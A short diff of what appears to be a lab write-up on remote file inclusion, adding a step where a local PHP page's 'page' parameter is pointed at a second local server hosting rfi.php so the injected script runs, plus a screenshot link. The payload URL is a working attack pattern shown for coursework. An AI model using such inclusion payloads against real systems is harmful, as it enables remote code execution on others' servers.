@@ -79,4 +79,7 @@ echo "</pre>";
 ?>
 ```
 
-I then 
+I then navigated to `http://127.0.0.1:9000/index.php?page=http://127.0.0.1:8000/rfi.php` which executed my command. I took a screenshot for my fourth deliverable:
+
+<img alt="{E9E4B365-DDA5-4B76-92B0-CC750FCF09AD}" src="https://github.com/user-attachments/assets/427484dc-77e0-4a3c-97b2-70b14d2be95e" />
+
